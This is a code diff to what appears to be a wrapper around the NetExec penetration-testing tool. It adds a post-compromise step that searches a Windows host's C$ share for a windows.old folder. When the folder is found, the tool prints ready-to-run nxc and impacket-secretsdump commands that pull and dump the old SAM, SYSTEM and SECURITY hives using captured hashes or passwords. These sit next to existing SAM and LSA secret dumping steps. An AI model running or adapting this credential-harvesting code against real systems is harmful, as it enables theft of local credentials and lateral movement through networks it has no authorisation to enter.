@@ -243,6 +243,7 @@ class TargetResult:
     target: str
     real_ip: str = ""; hostname: str = ""; domain: str = ""
     is_dc: bool = False; elapsed: float = 0.0
+    windows_old: bool = False                       # C:\windows.old present (old hives)
     open_protocols:   list[str]  = field(default_factory=list)
     closed_protocols: list[str]  = field(default_factory=list)
     successes:        list[Success] = field(default_factory=list)
@@ -1951,6 +1952,23 @@ class NxcPlus:
     _LSA_KEYS = ("aes256-cts", "aes128-cts", "des-cbc", "plain_password_hex",
                  "dpapi_machinekey", "dpapi_userkey", "NL$KM")
 
+    @staticmethod
+    def _windows_old_lines(ip: str, s: "Success", spider_out: str) -> list[str]:
+        """If a C$ spider confirmed C:\\windows.old, return the finding + the exact
+        offline-hive dump commands; else []. A previous install's SAM/SYSTEM hold
+        local creds a live --sam dump never sees (often still valid elsewhere)."""
+        if not re.search(r"windows\.old", spider_out, re.I):
+            return []
+        cf = f"-H {s.secret}" if s.is_hash else f"-p {s.secret}"
+        la = " --local-auth" if s.local_auth else ""
+        hive = lambda f: (f"   nxc smb {ip} -u {s.user} {cf}{la} --share C$ "
+                          f'--get-file "windows.old\\Windows\\System32\\config\\{f}" {f.lower()}.old')
+        return [f"{YELLOW}-> C:\\windows.old PRESENT — a previous install's SAM/SYSTEM "
+                f"hives (local creds --sam misses, often reused). Dump them offline:{RESET}",
+                hive("SAM"), hive("SYSTEM"), hive("SECURITY"),
+                "   impacket-secretsdump -sam sam.old -system system.old "
+                "-security security.old LOCAL"]
+
     def _enrich(self, result: "TargetResult") -> None:
         """Run the post-hit credentialed enumeration on a result: shares on an
         anon/guest hit, and the full cred-enum ladder on a valid SMB login. Slow
@@ -1989,7 +2007,13 @@ class NxcPlus:
                        ("GPP autologin (SYSVOL)", base() + ["-M", "gpp_autologin"])]
         if s.is_admin:
             checks += [("SAM hashes (local)",   base() + ["--sam"]),
-                       ("LSA secrets",          base() + ["--lsa"])]
+                       ("LSA secrets",          base() + ["--lsa"]),
+                       # C:\windows.old holds a previous install's SAM/SYSTEM hives
+                       # (pre-upgrade/reset local creds, often still valid elsewhere)
+                       # that a live --sam dump misses. Confirm it's actually there,
+                       # then the report hands over the offline-dump commands.
+                       ("windows.old", base() + ["--spider", "C$",
+                                                 "--pattern", "windows.old", "--depth", "2"])]
         out: list[tuple[str, list[str]]] = []
         tunneled = self._link_tunneled(ip)
         for label, cmd in checks:
@@ -2079,6 +2103,12 @@ class NxcPlus:
                 for l in lines:
                     if re.search(r"(?i)password", l):
                         result.plaintext.append(l)
+            elif label == "windows.old":
+                # Only surface it if the spider actually found windows.old on C$ —
+                # a confirmed hit, with the exact offline-hive dump to run next.
+                lines = self._windows_old_lines(ip, s, so)
+                if lines:
+                    result.windows_old = True
 
             if lines:
                 out.append((label, lines))
